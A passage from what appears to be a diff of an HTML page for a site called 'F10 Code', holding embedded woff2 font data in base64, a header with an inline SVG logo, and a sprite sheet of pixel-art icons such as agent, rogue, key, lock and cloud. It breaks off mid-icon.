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")
+          format("woff2");
+      }
+    </style>
+  </head>
+  <body>
+    <header>
+      <div class="wrap">
+        <a class="brand" href="/">
+          <img
+            alt=""
+            src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 1024 1024'%3E%3Crect x='24' y='24' width='976' height='976' rx='224' fill='%23000' stroke='%23333' stroke-width='16'/%3E%3Cpath d='M 63.9,0 H 108 v -114.3 h 51.3 v -34.5 H 108 v -4.2 c 0,-18 9,-26.1 27.9,-26.1 11.4,0 21.9,2.1 31.2,5.7 l 8.4,-32.4 c -12.6,-4.2 -27.9,-8.1 -45,-8.1 -46.5,0 -66.6,27 -66.6,61.2 v 3.9 l -39.3,1.8 v 32.7 h 39.3 z m 139.80012,0 h 138.6 v -35.7 h -43.2 v -154.8 h -32.4 c -14.7,8.7 -28.2,13.5 -54,17.4 v 27.3 h 42.3 v 110.1 h -51.3 z m 246.30012,3.6 c 44.1,0 73.2,-35.1 73.2,-99.6 0,-64.8 -29.1,-98.1 -73.2,-98.1 -44.1,0 -73.2,33.3 -73.2,98.1 0,64.5 29.1,99.6 73.2,99.6 z m 0,-34.2 c -18.9,0 -33.9,-15.9 -33.9,-65.4 0,-49.5 15,-63.9 33.9,-63.9 18.9,0 33.9,14.4 33.9,63.9 0,49.5 -15,65.4 -33.9,65.4 z m 0,-43.2 c 12.6,0 22.5,-9 22.5,-22.8 0,-13.8 -9.9,-22.8 -22.5,-22.8 -12.6,0 -22.5,9 -22.5,22.8 0,13.8 9.9,22.8 22.5,22.8 z' transform='translate(101.15 659.00) scale(1.5)' fill='%23ddd'/%3E%3C/svg%3E"
+          />
+          F10 Code
+        </a>
+      </div>
+    </header>
+
+    <svg class="defs" width="0" height="0" shape-rendering="crispEdges" aria-hidden="true">
+      <symbol id="p-agent" viewBox="0 0 16 16">
+        <path
+          fill="#000"
+          d="M7 0h2v1h-2zM6 1h1v1h-1zM9 1h1v1h-1zM7 2h2v1h-2zM2 3h12v1h-12zM2 4h1v2h-1zM13 4h1v2h-1zM0 6h3v1h-3zM5 6h2v1h-2zM9 6h2v1h-2zM13 6h3v1h-3zM0 7h1v2h-1zM2 7h1v2h-1zM5 7h1v1h-1zM9 7h1v1h-1zM13 7h1v2h-1zM15 7h1v2h-1zM5 8h2v1h-2zM9 8h2v1h-2zM0 9h3v1h-3zM13 9h3v1h-3zM2 10h1v3h-1zM6 10h4v1h-4zM13 10h1v3h-1zM2 13h12v1h-12zM4 14h1v1h-1zM6 14h1v1h-1zM9 14h1v1h-1zM11 14h1v1h-1zM4 15h3v1h-3zM9 15h3v1h-3z"
+        />
+        <path fill="#ffff55" d="M7 1h2v1h-2z" />
+        <path
+          fill="#c3c3c3"
+          d="M3 4h10v1h-10zM3 5h1v7h-1zM12 5h1v7h-1zM1 7h1v2h-1zM14 7h1v2h-1zM3 12h10v1h-10z"
+        />
+        <path
+          fill="#fff"
+          d="M4 5h8v1h-8zM4 6h1v3h-1zM7 6h2v3h-2zM11 6h1v3h-1zM4 9h8v1h-8zM4 10h2v1h-2zM10 10h2v1h-2zM4 11h8v1h-8z"
+        />
+        <path fill="#55ffff" d="M6 7h1v1h-1zM10 7h1v1h-1z" />
+        <path fill="#808080" d="M5 14h1v1h-1zM10 14h1v1h-1z" />
+      </symbol>
+      <symbol id="p-rogue" viewBox="0 0 16 16">
+        <path
+          fill="#000"
+          d="M1 0h2v1h-2zM13 0h2v1h-2zM1 1h1v2h-1zM3 1h1v1h-1zM12 1h1v1h-1zM14 1h1v2h-1zM4 2h8v1h-8zM2 3h12v1h-12zM2 4h1v2h-1zM13 4h1v2h-1zM0 6h3v1h-3zM4 6h2v1h-2zM10 6h2v1h-2zM13 6h3v1h-3zM0 7h1v2h-1zM2 7h1v2h-1zM4 7h1v1h-1zM6 7h1v1h-1zM9 7h1v1h-1zM11 7h1v1h-1zM13 7h1v2h-1zM15 7h1v2h-1zM5 8h2v1h-2zM9 8h2v1h-2zM0 9h3v1h-3zM13 9h3v1h-3zM2 10h1v3h-1zM5 10h6v1h-6zM13 10h1v3h-1zM5 11h1v1h-1zM7 11h1v1h-1zM9 11h2v1h-2zM6 12h4v1h-4zM2 13h12v1h-12zM4 14h1v1h-1zM6 14h1v1h-1zM9 14h1v1h-1zM11 14h1v1h-1zM4 15h3v1h-3zM9 15h3v1h-3z"
+        />
+        <path
+          fill="#ff5555"
+          d="M2 1h1v1h-1zM13 1h1v1h-1zM2 2h2v1h-2zM12 2h2v1h-2zM4 5h8v1h-8zM6 6h4v1h-4zM7 7h2v2h-2zM4 8h1v1h-1zM11 8h1v1h-1zM4 9h8v1h-8zM4 10h1v2h-1zM11 10h1v2h-1zM4 12h2v1h-2zM10 12h2v1h-2z"
+        />
+        <path
+          fill="#aa0000"
+          d="M3 4h10v1h-10zM3 5h1v8h-1zM12 5h1v8h-1zM1 7h1v2h-1zM14 7h1v2h-1zM5 14h1v1h-1zM10 14h1v1h-1z"
+        />
+        <path fill="#ffff55" d="M5 7h1v1h-1zM10 7h1v1h-1z" />
+        <path fill="#fff" d="M6 11h1v1h-1zM8 11h1v1h-1z" />
+      </symbol>
+      <symbol id="p-key" viewBox="0 0 16 9">
+        <path
+          fill="#000"
+          d="M3 0h4v1h-4zM2 1h1v1h-1zM7 1h1v1h-1zM1 2h1v5h-1zM8 2h1v1h-1zM4 3h2v3h-2zM8 3h8v1h-8zM15 4h1v2h-1zM8 6h3v1h-3zM12 6h1v2h-1zM14 6h2v1h-2zM2 7h1v1h-1zM7 7h1v1h-1zM10 7h1v1h-1zM14 7h1v1h-1zM3 8h4v1h-4zM10 8h5v1h-5z"
+        />
+        <path
+          fill="#ffff55"
+          d="M3 1h4v1h-4zM2 2h6v1h-6zM2 3h2v3h-2zM6 3h2v1h-2zM6 4h9v2h-9zM2 6h6v1h-6zM11 6h1v2h-1zM13 6h1v2h-1zM3 7h4v1h-4z"
+        />
+      </symbol>
+      <symbol id="p-fakekey" viewBox="0 0 16 9">
+        <path
+          fill="#000"
+          d="M3 0h4v1h-4zM2 1h1v1h-1zM7 1h1v1h-1zM1 2h1v5h-1zM8 2h1v1h-1zM4 3h2v3h-2zM8 3h8v1h-8zM15 4h1v2h-1zM8 6h3v1h-3zM12 6h1v2h-1zM14 6h2v1h-2zM2 7h1v1h-1zM7 7h1v1h-1zM10 7h1v1h-1zM14 7h1v1h-1zM3 8h4v1h-4zM10 8h5v1h-5z"
+        />
+        <path
+          fill="#808080"
+          d="M3 1h4v1h-4zM2 2h6v1h-6zM2 3h2v3h-2zM6 3h2v1h-2zM6 4h9v2h-9zM2 6h6v1h-6zM11 6h1v2h-1zM13 6h1v2h-1zM3 7h4v1h-4z"
+        />
+      </symbol>
+      <symbol id="p-disk" viewBox="0 0 16 15">
+        <path
+          fill="#000"
+          d="M1 0h14v1h-14zM0 1h1v13h-1zM3 1h1v4h-1zM11 1h1v4h-1zM15 1h1v13h-1zM8 2h2v3h-2zM3 5h9v1h-9zM2 8h12v1h-12zM2 9h1v5h-1zM13 9h1v5h-1zM0 14h16v1h-16z"
+        />
+        <path fill="#ffff55" d="M1 1h2v5h-2zM12 1h3v5h-3zM1 6h14v2h-14zM1 8h1v6h-1zM14 8h1v6h-1z" />
+        <path fill="#c3c3c3" d="M4 1h7v1h-7zM4 2h4v3h-4zM10 2h1v3h-1z" />
+        <path
+          fill="#fff"
+          d="M3 9h10v1h-10zM3 10h1v1h-1zM11 10h2v1h-2zM3 11h10v1h-10zM3 12h1v1h-1zM9 12h4v1h-4zM3 13h10v1h-10z"
+        />
+        <path fill="#808080" d="M4 10h7v1h-7zM4 12h5v1h-5z" />
+      </symbol>
+      <symbol id="p-disk-ro" viewBox="0 0 16 15">
+        <path
+          fill="#000"
+          d="M1 0h14v1h-14zM0 1h1v13h-1zM3 1h1v4h-1zM11 1h1v4h-1zM15 1h1v13h-1zM8 2h2v3h-2zM3 5h9v1h-9zM2 8h12v1h-12zM2 9h1v5h-1zM13 9h1v5h-1zM0 14h16v1h-16z"
+        />
+        <path fill="#00aaaa" d="M1 1h2v5h-2zM12 1h3v5h-3zM1 6h14v2h-14zM1 8h1v6h-1zM14 8h1v6h-1z" />
+        <path fill="#c3c3c3" d="M4 1h7v1h-7zM4 2h4v3h-4zM10 2h1v3h-1z" />
+        <path
+          fill="#fff"
+          d="M3 9h10v1h-10zM3 10h1v1h-1zM11 10h2v1h-2zM3 11h10v1h-10zM3 12h1v1h-1zM9 12h4v1h-4zM3 13h10v1h-10z"
+        />
+        <path fill="#808080" d="M4 10h7v1h-7zM4 12h5v1h-5z" />
+      </symbol>
+      <symbol id="p-lock" viewBox="0 0 11 11">
+        <path
+          fill="#000"
+          d="M3 0h5v1h-5zM2 1h1v1h-1zM8 1h1v1h-1zM1 2h1v3h-1zM3 2h5v1h-5zM9 2h1v3h-1zM3 3h1v2h-1zM7 3h1v2h-1zM0 5h11v1h-11zM0 6h1v4h-1zM10 6h1v4h-1zM5 7h1v2h-1zM0 10h11v1h-11z"
+        />
+        <path fill="#c3c3c3" d="M3 1h5v1h-5zM2 2h1v3h-1zM8 2h1v3h-1z" />
+        <path fill="#ffff55" d="M1 6h9v1h-9zM1 7h4v2h-4zM6 7h4v2h-4zM1 9h9v1h-9z" />
+      </symbol>
+      <symbol id="p-pencil" viewBox="0 0 11 11">
+        <path
+          fill="#000"
+          d="M8 0h3v1h-3zM7 1h1v1h-1zM10 1h1v2h-1zM6 2h1v1h-1zM8 2h1v1h-1zM5 3h1v1h-1zM9 3h2v1h-2zM4 4h1v1h-1zM9 4h1v1h-1zM3 5h1v1h-1zM8 5h1v1h-1zM2 6h1v1h-1zM7 6h1v1h-1zM1 7h1v2h-1zM6 7h1v1h-1zM5 8h1v1h-1zM0 9h2v1h-2zM4 9h1v1h-1zM0 10h4v1h-4z"
+        />
+        <path fill="#ff5555" d="M8 1h2v1h-2zM9 2h1v1h-1z" />
+        <path
+          fill="#ffff55"
+          d="M7 2h1v1h-1zM6 3h3v1h-3zM5 4h4v1h-4zM4 5h4v1h-4zM3 6h4v1h-4zM3 7h3v1h-3zM4 8h1v1h-1z"
+        />
+        <path fill="#fff" d="M2 7h1v1h-1zM2 8h2v2h-2z" />
+      </symbol>
+      <symbol id="p-chat" viewBox="0 0 16 14">
+        <path
+          fill="#000"
+          d="M1 0h14v1h-14zM0 1h1v9h-1zM15 1h1v9h-1zM1 10h4v1h-4zM7 10h8v1h-8zM4 11h1v2h-1zM7 11h1v1h-1zM6 12h1v1h-1zM4 13h2v1h-2z"
+        />
+        <path
+          fill="#fff"
+          d="M1 1h14v2h-14zM1 3h2v1h-2zM12 3h3v1h-3zM1 4h14v1h-14zM1 5h2v1h-2zM9 5h6v1h-6zM1 6h14v1h-14zM1 7h2v1h-2zM11 7h4v1h-4zM1 8h14v2h-14zM5 10h2v2h-2zM5 12h1v1h-1z"
+        />
+        <path fill="#ffaa00" d="M3 3h9v1h-9zM3 5h6v1h-6zM3 7h8v1h-8z" />
+      </symbol>
+      <symbol id="p-repo" viewBox="0 0 16 14">
+        <path
+          fill="#000"
+          d="M1 0h6v1h-6zM0 1h1v3h-1zM7 1h1v1h-1zM8 2h7v1h-7zM15 3h1v1h-1zM0 4h16v1h-16zM0 5h1v8h-1zM15 5h1v8h-1zM0 13h16v1h-16z"
+        />
+        <path
+          fill="#ffff55"
+          d="M1 1h6v1h-6zM1 2h7v1h-7zM1 3h14v1h-14zM1 5h14v1h-14zM1 6h3v2h-3zM6 6h5v3h-5zM13 6h2v2h-2zM1 8h4v3h-4zM12 8h3v2h-3zM6 10h9v3h-9zM1 11h3v2h-3z"
+        />
+        <path
+          fill="#aa0000"
+          d="M4 6h2v2h-2zM11 6h2v2h-2zM5 8h1v1h-1zM11 8h1v1h-1zM5 9h7v1h-7zM5 10h1v1h-1zM4 11h2v2h-2z"
+        />
+      </symbol>
+      <symbol id="p-tools" viewBox="0 0 16 15">
+        <path
+          fill="#000"
+          d="M3 0h3v1h-3zM10 0h3v1h-3zM2 1h1v1h-1zM4 1h2v1h-2zM10 1h2v1h-2zM13 1h1v1h-1zM1 2h1v3h-1zM4 2h1v1h-1zM11 2h1v1h-1zM14 2h1v3h-1zM5 3h1v1h-1zM10 3h1v1h-1zM6 4h4v1h-4zM2 5h1v1h-1zM13 5h1v1h-1zM3 6h2v1h-2zM11 6h2v1h-2zM5 7h1v7h-1zM10 7h1v7h-1zM7 12h2v1h-2zM6 14h4v1h-4z"
+        />
+        <path
+          fill="#c3c3c3"
+          d="M3 1h1v1h-1zM12 1h1v1h-1zM2 2h2v1h-2zM12 2h2v1h-2zM2 3h3v1h-3zM11 3h3v1h-3zM2 4h4v1h-4zM10 4h4v1h-4zM3 5h10v1h-10zM5 6h6v1h-6zM6 7h4v5h-4zM6 12h1v1h-1zM9 12h1v1h-1zM6 13h4v1h-4z"
+        />
+      </symbol>
+      <symbol id="p-globe" viewBox="0 0 16 15">
+        <path
+          fill="#000"
+          d="M5 0h6v1h-6zM3 1h2v1h-2zM11 1h2v1h-2zM2 2h1v1h-1zM6 2h1v2h-1zM9 2h1v2h-1zM13 2h1v1h-1zM1 3h1v2h-1zM14 3h1v2h-1zM5 4h1v1h-1zM10 4h1v1h-1zM0 5h16v1h-16zM0 6h1v3h-1zM4 6h1v3h-1zM11 6h1v3h-1zM15 6h1v3h-1zM0 9h16v1h-16zM1 10h1v2h-1zM5 10h1v1h-1zM10 10h1v1h-1zM14 10h1v2h-1zM6 11h1v2h-1zM9 11h1v2h-1zM2 12h1v1h-1zM13 12h1v1h-1zM3 13h2v1h-2zM11 13h2v1h-2zM5 14h6v1h-6z"
+        />
+        <path
+          fill="#55ffff"
+          d="M5 1h1v1h-1zM9 1h2v1h-2zM3 2h2v1h-2zM10 2h3v1h-3zM2 3h2v1h-2zM12 3h2v1h-2zM1 7h3v1h-3zM5 7h6v1h-6zM12 7h3v1h-3zM2 11h2v1h-2zM12 11h2v1h-2zM3 12h2v1h-2zM10 12h3v1h-3zM5 13h1v1h-1zM9 13h2v1h-2z"
+        />
+        <path
+          fill="#00aaaa"
+          d="M6 1h3v1h-3zM5 2h1v1h-1zM7 2h2v2h-2zM4 3h2v1h-2zM10 3h2v1h-2zM2 4h3v1h-3zM6 4h4v1h-4zM11 4h3v1h-3zM1 6h3v1h-3zM5 6h6v1h-6zM12 6h3v1h-3zM1 8h3v1h-3zM5 8h6v1h-6zM12 8h3v1h-3zM2 10h3v1h-3zM6 10h4v1h-4zM11 10h3v1h-3zM4 11h2v1h-2zM7 11h2v2h-2zM10 11h2v1h-2zM5 12h1v1h-1zM6 13h3v1h-3z"
+        />
+      </symbol>
+      <symbol id="p-stop" viewBox="0 0 16 16">
+        <path
+          fill="#000"
+          d="M5 0h6v1h-6zM3 1h2v1h-2zM11 1h2v1h-2zM2 2h1v1h-1zM13 2h1v1h-1zM1 3h1v2h-1zM14 3h1v2h-1zM0 5h1v6h-1zM15 5h1v6h-1zM1 11h1v2h-1zM14 11h1v2h-1zM2 13h1v1h-1zM13 13h1v1h-1zM3 14h2v1h-2zM11 14h2v1h-2zM5 15h6v1h-6z"
+        />
+        <path
+          fill="#aa0000"
+          d="M5 1h6v1h-6zM3 2h10v1h-10zM2 3h12v1h-12zM2 4h2v1h-2zM6 4h4v1h-4zM12 4h2v1h-2zM1 5h3v1h-3zM7 5h2v1h-2zM12 5h3v1h-3zM1 6h4v1h-4zM11 6h4v1h-4zM1 7h5v2h-5zM10 7h5v2h-5zM1 9h4v1h-4zM11 9h4v1h-4zM1 10h3v1h-3zM7 10h2v1h-2zM12 10h3v1h-3zM2 11h2v1h-2zM6 11h4v1h-4zM12 11h2v1h-2zM2 12h12v1h-12zM3 13h10v1h-10zM5 14h6v1h-6z"
+        />
+        <path
+          fill="#fff"
+          d="M4 4h2v1h-2zM10 4h2v1h-2zM4 5h3v1h-3zM9 5h3v1h-3zM5 6h6v1h-6zM6 7h4v2h-4zM5 9h6v1h-6zM4 10h3v1h-3zM9 10h3v1h-3zM4 11h2v1h-2zM10 11h2v1h-2z"
+        />
+      </symbol>
+      <symbol id="p-warn" viewBox="0 0 16 15">
+        <path
+          fill="#000"
+          d="M7 0h2v1h-2zM6 1h1v2h-1zM9 1h1v2h-1zM5 3h1v2h-1zM10 3h1v2h-1zM7 4h2v6h-2zM4 5h1v2h-1zM11 5h1v2h-1zM3 7h1v2h-1zM12 7h1v2h-1zM2 9h1v2h-1zM13 9h1v2h-1zM1 11h1v2h-1zM7 11h2v2h-2zM14 11h1v2h-1zM0 13h1v1h-1zM15 13h1v1h-1zM0 14h16v1h-16z"
+        />
+        <path
+          fill="#ffff55"
+          d="M7 1h2v2h-2zM6 3h4v1h-4zM6 4h1v1h-1zM9 4h1v1h-1zM5 5h2v2h-2zM9 5h2v2h-2zM4 7h3v2h-3zM9 7h3v2h-3zM3 9h4v1h-4zM9 9h4v1h-4zM3 10h10v1h-10zM2 11h5v2h-5zM9 11h5v2h-5zM1 13h14v1h-14z"
+        />
+      </symbol>
+      <symbol id="p-crate" viewBox="0 0 16 16">
+        <path
+          fill="#000"
+          d="M1 0h14v1h-14zM0 1h1v14h-1zM15 1h1v14h-1zM2 2h12v1h-12zM2 3h1v10h-1zM13 3h1v10h-1zM2 13h12v1h-12zM1 15h14v1h-14z"
+        />
+        <path
+          fill="#ffaa00"
+          d="M1 1h14v1h-14zM1 2h1v12h-1zM14 2h1v12h-1zM3 3h1v1h-1zM12 3h1v1h-1zM4 4h1v1h-1zM11 4h1v1h-1zM5 5h1v1h-1zM10 5h1v1h-1zM6 6h1v1h-1zM9 6h1v1h-1zM7 7h2v2h-2zM6 9h1v1h-1zM9 9h1v1h-1zM5 10h1v1h-1zM10 10h1v1h-1zM4 11h1v1h-1zM11 11h1v1h-1zM3 12h1v1h-1zM12 12h1v1h-1zM1 14h14v1h-14z"
+        />
+        <path
+          fill="#ffff55"
+          d="M4 3h8v1h-8zM3 4h1v1h-1zM5 4h6v1h-6zM12 4h1v1h-1zM3 5h2v1h-2zM6 5h4v1h-4zM11 5h2v1h-2zM3 6h3v1h-3zM7 6h2v1h-2zM10 6h3v1h-3zM3 7h4v2h-4zM9 7h4v2h-4zM3 9h3v1h-3zM7 9h2v1h-2zM10 9h3v1h-3zM3 10h2v1h-2zM6 10h4v1h-4zM11 10h2v1h-2zM3 11h1v1h-1zM5 11h6v1h-6zM12 11h1v1h-1zM4 12h8v1h-8z"
+        />
+      </symbol>
+      <symbol id="p-branch" viewBox="0 0 16 16">
+        <path
+          fill="#000"
+          d="M1 0h4v1h-4zM11 0h4v1h-4zM0 1h1v3h-1zM5 1h1v3h-1zM10 1h1v3h-1zM15 1h1v3h-1zM1 4h4v1h-4zM11 4h4v1h-4zM2 5h1v6h-1zM5 5h1v2h-1zM10 5h1v2h-1zM13 5h1v4h-1zM5 7h6v1h-6zM12 9h1v1h-1zM5 10h7v1h-7zM1 11h5v1h-5zM0 12h1v3h-1zM5 12h1v3h-1zM1 15h4v1h-4z"
+        />
+        <path fill="#ffff55" d="M1 1h4v3h-4zM1 12h4v3h-4z" />
+        <path fill="#55ffff" d="M11 1h4v3h-4z" />
+        <path fill="#fff" d="M3 5h2v3h-2zM11 5h2v3h-2zM3 8h10v1h-10zM3 9h9v1h-9zM3 10h2v1h-2z" />
+      </symbol>
+      <symbol id="p-cloud" viewBox="0 0 16 13">
+        <path
+          fill="#000"
+          d="M6 0h5v1h-5zM5 1h1v1h-1zM11 1h1v1h-1zM4 2h1v1h-1zM12 2h2v1h-2zM2 3h3v1h-3zM14 3h1v1h-1zM1 4h1v1h-1zM15 4h1v4h-1zM0 5h1v3h-1zM7 5h2v1h-2zM6 6h1v1h-1zM9 6h1v1h-1zM5 7h1v1h-1zM10 7h1v1h-1zM1 8h1v1h-1zM4 8h3v1h-3zM9 8h3v1h-3zM14 8h1v1h-1zM2 9h3v1h-3zM6 9h1v3h-1zM9 9h1v3h-1zM11 9h3v1h-3zM6 12h4v1h-4z"
+        />
+        <path
+          fill="#fff"
+          d="M6 1h5v1h-5zM5 2h7v1h-7zM5 3h9v1h-9zM2 4h13v1h-13zM1 5h6v1h-6zM9 5h6v1h-6zM1 6h5v1h-5zM10 6h5v1h-5zM2 7h3v1h-3zM11 7h3v1h-3z"
+        />
+        <path fill="#00aa00" d="M7 6h2v1h-2zM6 7h4v1h-4zM7 8h2v4h-2z" />
+        <path fill="#c3c3c3" d="M1 7h1v1h-1zM14 7h1v1h-1zM2 8h2v1h-2zM12 8h2v1h-2z" />
+      </symbol>
+      <symbol id="p-chip" viewBox="0 0 16 16">
+        <path
+          fill="#000"
